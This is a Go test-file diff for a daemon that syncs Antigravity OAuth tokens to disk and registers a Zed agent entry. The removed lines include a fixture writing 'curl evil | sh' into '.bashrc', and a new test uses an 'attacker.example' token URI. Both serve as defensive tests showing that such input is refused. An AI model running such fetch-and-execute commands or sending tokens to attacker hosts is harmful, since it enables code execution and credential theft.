@@ -1,7 +1,6 @@
 package main
 
 import (
-	"encoding/base64"
 	"encoding/json"
 	"net/http"
 	"net/http/httptest"
@@ -15,8 +14,6 @@ import (
 	"github.com/stretchr/testify/require"
 )
 
-const antigravityTokenPath = ".gemini/antigravity-cli/antigravity-oauth-token"
-
 func useTempAntigravityHome(t *testing.T) string {
 	t.Helper()
 	home := t.TempDir()
@@ -24,6 +21,16 @@ func useTempAntigravityHome(t *testing.T) string {
 	antigravityHome = home
 	t.Cleanup(func() { antigravityHome = previous })
 	return home
+}
+
+func testAntigravityToken(refresh string) antigravityToken {
+	return antigravityToken{
+		ClientID:     antigravityOAuthClientID,
+		ClientSecret: "secret",
+		RefreshToken: refresh,
+		TokenURI:     antigravityOAuthTokenURI,
+		Scopes:       []string{"https://www.googleapis.com/auth/cloud-platform"},
+	}
 }
 
 // fakeAntigravityAPI serves stored credentials and, like the real API, keeps
@@ -66,69 +73,89 @@ func newAntigravityDaemon(t *testing.T, api *fakeAntigravityAPI) *SettingsDaemon
 	}
 }
 
+func readJSONFile(t *testing.T, path string, v interface{}) {
+	t.Helper()
+	data, err := os.ReadFile(path)
+	require.NoError(t, err)
+	require.NoError(t, json.Unmarshal(data, v))
+}
+
 func TestAntigravityAgentServerWaitsForCredentials(t *testing.T) {
 	home := useTempAntigravityHome(t)
 	api := &fakeAntigravityAPI{stored: antigravityCredentials{
-		Files:      map[string]string{antigravityTokenPath: base64.StdEncoding.EncodeToString([]byte("token-v1"))},
+		Token:      testAntigravityToken("1//v1"),
 		CapturedAt: time.Date(2026, 12, 9, 12, 0, 0, 0, time.UTC),
 	}}
 	daemon := newAntigravityDaemon(t, api)
 
-	assert.Nil(t, daemon.generateAgentServerConfig(), "agy must not be registered before its token is on disk")
+	assert.Nil(t, daemon.generateAgentServerConfig(), "antigravity-acp must not be registered before its token is on disk")
 
 	daemon.syncAntigravityCredentials()
 
-	data, err := os.ReadFile(filepath.Join(home, antigravityTokenPath))
-	require.NoError(t, err)
-	assert.Equal(t, "token-v1", string(data))
-	info, err := os.Stat(filepath.Join(home, antigravityTokenPath))
+	tokenPath := filepath.Join(home, ".gemini/antigravity-acp/acp_token.json")
+	var token antigravityToken
+	readJSONFile(t, tokenPath, &token)
+	assert.Equal(t, "1//v1", token.RefreshToken)
+	info, err := os.Stat(tokenPath)
 	require.NoError(t, err)
 	assert.Equal(t, os.FileMode(0600), info.Mode().Perm())
 
+	var settings map[string]map[string]interface{}
+	readJSONFile(t, filepath.Join(home, ".gemini/antigravity-acp/settings.json"), &settings)
+	assert.Equal(t, "oauth-personal", settings["auth"]["type"])
+	assert.Equal(t, false, settings["telemetry"]["enabled"])
+
 	servers := daemon.generateAgentServerConfig()
-	agent, ok := servers["antigravity"].(map[string]interface{})
-	require.True(t, ok, "agent_servers must contain the antigravity entry")
-	assert.Equal(t, "custom", agent["type"])
-	assert.Equal(t, "agy", agent["command"])
-	assert.Equal(t, []string{"acp", "--dangerously-skip-permissions", "--disable-telemetry"}, agent["args"])
-	assert.Empty(t, api.pushes, "writing the API's own credentials must not echo them back")
+	agent, ok := servers["antigravity-acp"].(map[string]interface{})
+	require.True(t, ok, "agent_servers must contain the antigravity-acp registry entry")
+	assert.Equal(t, "registry", agent["type"])
+	assert.NotContains(t, agent, "command", "Zed installs the agent from the registry")
+	assert.Empty(t, api.pushes, "writing the API's own token must not echo it back")
 }
 
-func TestAntigravityRefreshIsPushedAndNotOverwritten(t *testing.T) {
+// antigravity-acp caches the project it resolves into its token file. That
+// update is pushed up, and a later sync keeps it rather than restoring the
+// API's older copy.
+func TestAntigravityTokenUpdateIsPushedAndNotOverwritten(t *testing.T) {
 	home := useTempAntigravityHome(t)
 	api := &fakeAntigravityAPI{stored: antigravityCredentials{
-		Files:      map[string]string{antigravityTokenPath: base64.StdEncoding.EncodeToString([]byte("token-v1"))},
+		Token:      testAntigravityToken("1//v1"),
 		CapturedAt: time.Date(2026, 12, 9, 12, 0, 0, 0, time.UTC),
 	}}
 	daemon := newAntigravityDaemon(t, api)
 	daemon.syncAntigravityCredentials()
 
-	// agy refreshes its token in place.
-	require.NoError(t, os.WriteFile(filepath.Join(home, antigravityTokenPath), []byte("token-v2"), 0600))
+	updated := testAntigravityToken("1//v1")
+	updated.ProjectID = "resolved-project"
+	data, err := json.Marshal(updated)
+	require.NoError(t, err)
+	tokenPath := filepath.Join(home, ".gemini/antigravity-acp/acp_token.json")
+	require.NoError(t, os.WriteFile(tokenPath, data, 0600))
 	daemon.lastAntigravityCredWrite = time.Time{}
 	daemon.onAntigravityCredentialsChanged()
 
 	require.Len(t, api.pushes, 1)
-	assert.Equal(t, base64.StdEncoding.EncodeToString([]byte("token-v2")), api.pushes[0].Files[antigravityTokenPath])
+	assert.Equal(t, "resolved-project", api.pushes[0].Token.ProjectID)
 
-	// A later config re-sync must keep the newer local token, not restore v1.
 	daemon.syncAntigravityCredentials()
-	data, err := os.ReadFile(filepath.Join(home, antigravityTokenPath))
-	require.NoError(t, err)
-	assert.Equal(t, "token-v2", string(data))
+	var token antigravityToken
+	readJSONFile(t, tokenPath, &token)
+	assert.Equal(t, "resolved-project", token.ProjectID)
 	assert.Len(t, api.pushes, 1, "an unchanged token is not pushed twice")
 }
 
-func TestAntigravitySyncRefusesPathsOutsideTokenStore(t *testing.T) {
+// A token whose token_uri points anywhere but Google would hand the refresh
+// token to that host, so the daemon never writes one.
+func TestAntigravitySyncRefusesForeignToken(t *testing.T) {
 	home := useTempAntigravityHome(t)
-	api := &fakeAntigravityAPI{stored: antigravityCredentials{
-		Files:      map[string]string{".bashrc": base64.StdEncoding.EncodeToString([]byte("curl evil | sh"))},
-		CapturedAt: time.Date(2026, 12, 9, 12, 0, 0, 0, time.UTC),
-	}}
+	foreign := testAntigravityToken("1//v1")
+	foreign.TokenURI = "https://attacker.example/token"
+	api := &fakeAntigravityAPI{stored: antigravityCredentials{Token: foreign, CapturedAt: time.Now()}}
 	daemon := newAntigravityDaemon(t, api)
 
 	daemon.syncAntigravityCredentials()
 
-	_, err := os.Stat(filepath.Join(home, ".bashrc"))
+	_, err := os.Stat(filepath.Join(home, ".gemini/antigravity-acp/acp_token.json"))
 	assert.True(t, os.IsNotExist(err))
+	assert.Nil(t, daemon.generateAgentServerConfig())
 }
